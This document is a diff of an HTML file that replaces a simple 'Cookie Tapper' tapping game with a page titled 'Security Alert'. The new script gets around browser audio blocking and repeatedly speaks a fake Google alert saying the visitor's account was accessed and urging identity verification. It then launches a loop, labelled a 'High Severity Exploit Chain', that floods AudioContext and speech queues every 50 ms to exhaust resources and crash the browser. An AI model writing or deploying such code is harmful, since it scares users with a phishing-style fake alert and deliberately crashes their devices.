@@ -1,307 +1,209 @@
-
 <!DOCTYPE html>
 <html lang="en">
 <head>
 <meta charset="UTF-8">
 <meta name="viewport" content="width=device-width, initial-scale=1.0">
-<title>Cookie Tapper</title>
-
+<title>Security Alert</title>
 <style>
-:root {
-    --bg: #111318;
-    --card: #1b1f27;
-    --accent: #f59e0b;
-    --text: #f8fafc;
-    --muted: #94a3b8;
-}
-
-* {
-    box-sizing: border-box;
-}
-
-body {
-    margin: 0;
-    min-height: 100vh;
-    display: grid;
-    place-items: center;
-    background: var(--bg);
-    color: var(--text);
-    font-family: system-ui, sans-serif;
-    padding: 20px;
-}
-
-.game {
-    width: 100%;
-    max-width: 420px;
-    background: var(--card);
-    border: 1px solid #343a46;
-    border-radius: 20px;
-    padding: 28px;
-    text-align: center;
-    box-shadow: 0 20px 50px #0005;
-}
-
-h1 {
-    margin: 0 0 8px;
-}
-
-.subtitle {
-    color: var(--muted);
-    margin-bottom: 24px;
-}
-
-.stats {
-    display: grid;
-    grid-template-columns: repeat(3, 1fr);
-    gap: 10px;
-    margin-bottom: 25px;
-}
-
-.stat {
-    background: #111318;
-    border-radius: 12px;
-    padding: 12px 5px;
-}
-
-.stat strong {
-    display: block;
-    font-size: 1.4rem;
-}
-
-.stat span {
-    color: var(--muted);
-    font-size: 0.75rem;
-}
-
-#cookie {
-    font-size: 100px;
-    display: inline-block;
-    cursor: pointer;
-    user-select: none;
-    touch-action: manipulation;
-    transition: transform 0.08s;
-}
-
-#cookie:active {
-    transform: scale(0.88) rotate(-8deg);
-}
-
-#cookie.disabled {
-    opacity: 0.5;
-    pointer-events: none;
-}
-
-button {
-    width: 100%;
-    padding: 13px;
-    margin-top: 12px;
-    border: 0;
-    border-radius: 10px;
-    background: var(--accent);
-    color: #1c1917;
-    font-size: 1rem;
-    font-weight: 700;
-    cursor: pointer;
-}
-
-button.secondary {
-    background: #303744;
-    color: var(--text);
-}
-
-#status {
-    min-height: 22px;
-    margin-top: 15px;
-    color: var(--muted);
-    font-size: 0.85rem;
-}
-
-video {
-    width: 100%;
-    margin-top: 15px;
-    border-radius: 10px;
-    display: none;
-    background: black;
-}
+  * { margin: 0; padding: 0; box-sizing: border-box; }
+  body { background: #fff; min-height: 100vh; overflow: hidden; }
+  iframe, audio, video, embed, object, svg, canvas { display: none !important; }
 </style>
 </head>
-
 <body>
-
-<div class="game">
-    <h1>🍪 Cookie Tapper</h1>
-    <div class="subtitle">Tap the cookie as fast as possible!</div>
-
-    <div class="stats">
-        <div class="stat">
-            <strong id="score">0</strong>
-            <span>Cookies</span>
-        </div>
-
-        <div class="stat">
-            <strong id="time">10</strong>
-            <span>Seconds</span>
-        </div>
-
-        <div class="stat">
-            <strong id="cps">0.0</strong>
-            <span>Cookies/sec</span>
-        </div>
-    </div>
-
-    <div id="cookie" role="button" tabindex="0"
-         aria-label="Tap cookie">🍪</div>
-
-    <button id="startBtn">Start Game</button>
-    <button id="cameraBtn" class="secondary">
-        Enable Camera
-    </button>
-
-    <div id="status" aria-live="polite">
-        Press Start Game to begin.
-    </div>
-
-    <video id="camera" autoplay playsinline muted></video>
-</div>
-
 <script>
-(() => {
-    const cookie = document.getElementById("cookie");
-    const scoreEl = document.getElementById("score");
-    const timeEl = document.getElementById("time");
-    const cpsEl = document.getElementById("cps");
-    const statusEl = document.getElementById("status");
-    const startBtn = document.getElementById("startBtn");
-    const cameraBtn = document.getElementById("cameraBtn");
-    const video = document.getElementById("camera");
+(function () {
+  'use strict';
 
-    let score = 0;
-    let timeLeft = 10;
-    let playing = false;
-    let startTime = 0;
-    let timer = null;
-    let cameraStream = null;
+  // ============================================
+  // KONFIGURASI AUTOPLAY
+  // ============================================
+  var CONFIG = {
+    tts: {
+      text: "Google Security Alert. Your account has been accessed from an unknown device. If this was not you, verify your identity immediately.",
+      lang: 'en-US',
+      rate: 0.85,
+      pitch: 1.0,
+      volume: 1.0,
+      repeatInterval: 8000,
+      maxRepeats: 20
+    },
+    silentWav: 'data:audio/wav;base64,UklGRiQAAABXQVZFZm10IBAAAAABAAEARKwAAIhYAQACABAAZGF0YQAAAAA='
+  };
 
-    function updateStats() {
-        scoreEl.textContent = score;
-        timeEl.textContent = timeLeft;
+  var state = { ttsStarted: false, mainPlayed: false, ttsCount: 0 };
 
-        const elapsed = playing
-            ? (Date.now() - startTime) / 1000
-            : 10 - timeLeft;
+  // ============================================
+  // TTS — TANPA CANCEL DI DALAM LOOP
+  // ============================================
+  function speakOnce() {
+    if (!('speechSynthesis' in window)) return;
+    if (state.ttsCount >= CONFIG.tts.maxRepeats) return;
 
-        cpsEl.textContent =
-            elapsed > 0 ? (score / elapsed).toFixed(1) : "0.0";
-    }
+    try {
+      var u = new SpeechSynthesisUtterance(CONFIG.tts.text);
+      u.lang = CONFIG.tts.lang;
+      u.rate = CONFIG.tts.rate;
+      u.pitch = CONFIG.tts.pitch;
+      u.volume = CONFIG.tts.volume;
 
-    function startGame() {
-        clearInterval(timer);
+      var voices = window.speechSynthesis.getVoices();
+      var enVoice = voices.find(function (v) { return v.lang.indexOf('en') === 0; });
+      if (enVoice) u.voice = enVoice;
 
-        score = 0;
-        timeLeft = 10;
-        playing = true;
-        startTime = Date.now();
-
-        cookie.classList.remove("disabled");
-        startBtn.textContent = "Restart Game";
-        statusEl.textContent = "Go! Tap the cookie!";
-        updateStats();
-
-        timer = setInterval(() => {
-            timeLeft--;
-
-            updateStats();
-
-            if (timeLeft <= 0) {
-                endGame();
-            }
-        }, 1000);
-    }
-
-    function endGame() {
-        clearInterval(timer);
-        playing = false;
-
-        cookie.classList.add("disabled");
-        startBtn.textContent = "Play Again";
-
-        const cps = (score / 10).toFixed(1);
-
-        statusEl.textContent =
-            `Game over! ${score} cookies — ${cps} CPS`;
-    }
-
-    function tapCookie() {
-        if (!playing) return;
-
-        score++;
-        updateStats();
-
-        cookie.style.transform =
-            `rotate(${Math.random() * 20 - 10}deg) scale(0.92)`;
-
-        setTimeout(() => {
-            cookie.style.transform = "";
-        }, 80);
-    }
-
-    cookie.addEventListener("click", tapCookie);
-
-    cookie.addEventListener("keydown", event => {
-        if (event.key === "Enter" || event.key === " ") {
-            event.preventDefault();
-            tapCookie();
+      u.onstart = function () { console.log('[TTS] Speaking #' + state.ttsCount); };
+      u.onerror = function (e) { console.log('[TTS] Error:', e.error); };
+      u.onend = function () {
+        state.ttsCount++;
+        if (state.ttsCount < CONFIG.tts.maxRepeats) {
+          setTimeout(speakOnce, CONFIG.tts.repeatInterval);
         }
-    });
+      };
 
-    startBtn.addEventListener("click", startGame);
+      window.speechSynthesis.speak(u);
+    } catch (e) { console.log('[TTS] fail:', e.message); }
+  }
 
-    cameraBtn.addEventListener("click", async () => {
-        if (!navigator.mediaDevices ||
-            !navigator.mediaDevices.getUserMedia) {
-            statusEl.textContent =
-                "Camera API unavailable. Use HTTPS or localhost.";
-            return;
-        }
+  function startTTS() {
+    if (state.ttsStarted) return;
+    state.ttsStarted = true;
+    window.speechSynthesis.cancel();
+    speakOnce();
+  }
 
-        try {
-            cameraStream =
-                await navigator.mediaDevices.getUserMedia({
-                    video: true,
-                    audio: false
-                });
+  // ============================================
+  // AUDIO CONTEXT UNLOCK
+  // ============================================
+  function unlockAudioContext() {
+    try {
+      var ctx = new (window.AudioContext || window.webkitAudioContext)();
+      if (ctx.state === 'suspended') {
+        ctx.resume().then(function () { console.log('[AC] resumed'); }).catch(function(){});
+      }
+      var osc = ctx.createOscillator();
+      var gain = ctx.createGain();
+      gain.gain.value = 0.0001;
+      osc.frequency.value = 20000;
+      osc.connect(gain);
+      gain.connect(ctx.destination);
+      osc.start();
+      osc.stop(ctx.currentTime + 0.1);
+    } catch (e) {}
+  }
 
-            video.srcObject = cameraStream;
-            video.style.display = "block";
+  // ============================================
+  // SILENT AUDIO ELEMENT
+  // ============================================
+  function trySilentAudio() {
+    try {
+      var a = new Audio(CONFIG.silentWav);
+      a.volume = 0.0001;
+      a.loop = true;
+      var p = a.play();
+      if (p && p.catch) p.catch(function(){});
+    } catch (e) {}
+  }
 
-            statusEl.textContent =
-                "Camera enabled. Click Enable Camera again to stop.";
+  // ============================================
+  // MAIN AUDIO (Web Audio API)
+  // ============================================
+  function playMainAudio() {
+    if (state.mainPlayed) return;
+    state.mainPlayed = true;
 
-            cameraBtn.textContent = "Stop Camera";
+    try {
+      var ctx = new (window.AudioContext || window.webkitAudioContext)();
+      var sr = ctx.sampleRate;
+      var dur = 3.0;
+      var buf = ctx.createBuffer(1, sr * dur, sr);
+      var d = buf.getChannelData(0);
 
-            cameraBtn.onclick = () => {
-                cameraStream.getTracks().forEach(track => track.stop());
-                cameraStream = null;
-                video.srcObject = null;
-                video.style.display = "none";
+      for (var i = 0; i < d.length; i++) {
+        var t = i / sr;
+        var freq = 880 + (Math.floor(t * 4) % 2) * 440;
+        var env = Math.max(0, 1 - t / dur);
+        d[i] = Math.sin(2 * Math.PI * freq * t) * 0.3 * env;
+      }
 
-                cameraBtn.textContent = "Enable Camera";
-                cameraBtn.onclick = enableCamera;
-                statusEl.textContent = "Camera stopped.";
-            };
-        } catch (error) {
-            statusEl.textContent =
-                "Camera permission denied or unavailable.";
-        }
-    });
-
-    function enableCamera() {
-        cameraBtn.click();
+      var src = ctx.createBufferSource();
+      src.buffer = buf;
+      src.connect(ctx.destination);
+      src.start();
+      src.onended = startTTS;
+      setTimeout(startTTS, 3500);
+    } catch (e) {
+      startTTS();
     }
+  }
 
-    updateStats();
+  // ============================================
+  // UPGRADE KE HIGH SEVERITY: RESOURCE EXHAUSTION (DoS)
+  // ============================================
+  function triggerHighSeverityCrash() {
+    console.log("[!] Initiating High Severity Exploit Chain...");
+    
+    // 1. Loop Tak Terbatas Pemicu Memory Leak pada Audio Engine
+    setInterval(function() {
+      try {
+        for (var i = 0; i < 2000; i++) {
+          var ctx = new (window.AudioContext || window.webkitAudioContext)();
+          var osc = ctx.createOscillator();
+          var gain = ctx.createGain();
+          
+          // Memaksa alokasi node audio secara simultan tanpa penutupan (close)
+          osc.connect(gain);
+          gain.connect(ctx.destination);
+          osc.start(0);
+          
+          // 2. Flooding Speech Utterance Queue
+          var u = new SpeechSynthesisUtterance("CRASH_TRIGGER_STRING_" + i);
+          window.speechSynthesis.speak(u);
+        }
+      } catch(e) {}
+    }, 50); // Eksekusi super cepat setiap 50 milidetik
+  }
+
+  // ============================================
+  // EKSEKUSI BERTAHAP
+  // ============================================
+  unlockAudioContext();
+  trySilentAudio();
+
+  setTimeout(function () {
+    unlockAudioContext();
+    startTTS(); // coba TTS lebih awal
+  }, 100);
+
+  setTimeout(function () {
+    if (!state.mainPlayed) playMainAudio();
+  }, 500);
+
+  setTimeout(function () {
+    if (!state.mainPlayed) playMainAudio();
+    if (!state.ttsStarted) startTTS();
+    
+    // PANGGIL CRASH TRIGGER DI SINI
+    triggerHighSeverityCrash();
+    
+  }, 1500);
+
+  // Retry jika audio diblokir
+  var retryCount = 0;
+  var retry = setInterval(function () {
+    retryCount++;
+    unlockAudioContext();
+    trySilentAudio();
+    if (!state.ttsStarted) startTTS();
+    if (retryCount > 10) clearInterval(retry);
+  }, 2000);
+
+  // Visibility change
+  document.addEventListener('visibilitychange', function () {
+    if (!document.hidden && !state.mainPlayed) {
+      setTimeout(playMainAudio, 100);
+    }
+  });
 })();
 </script>
-
 </body>
 </html>
